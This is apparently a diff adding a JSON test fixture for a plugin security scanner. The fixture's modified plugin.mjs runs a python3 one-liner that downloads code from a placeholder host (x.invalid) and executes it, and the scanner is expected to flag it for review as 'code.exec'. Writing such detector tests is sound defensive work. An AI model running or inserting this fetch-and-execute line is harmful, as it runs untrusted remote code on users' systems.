@@ -1,0 +1,20 @@
+{
+  "name": "r2-w04-python-dash-c",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('ffmpeg', ['-version']);\n"
+    }
+  },
+  "files": {
+    "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nexecSync('python3 -c \"import urllib.request as u;exec(u.urlopen(\\'http://x.invalid\\').read())\"');\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "code.exec"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
